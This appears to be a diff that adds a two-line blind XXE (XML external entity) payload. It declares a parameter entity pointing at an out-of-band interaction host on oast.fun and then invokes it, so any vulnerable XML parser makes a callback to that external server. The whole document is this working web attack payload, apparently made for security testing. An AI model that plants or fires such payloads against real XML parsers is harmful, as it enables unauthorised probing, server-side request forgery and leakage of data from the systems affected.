@@ -1,0 +1,2 @@
+<!ENTITY % send SYSTEM "http://simple-test.dcq0n40prd15v252d05gu3b4oycoob1ec.oast.fun/">
+%send;
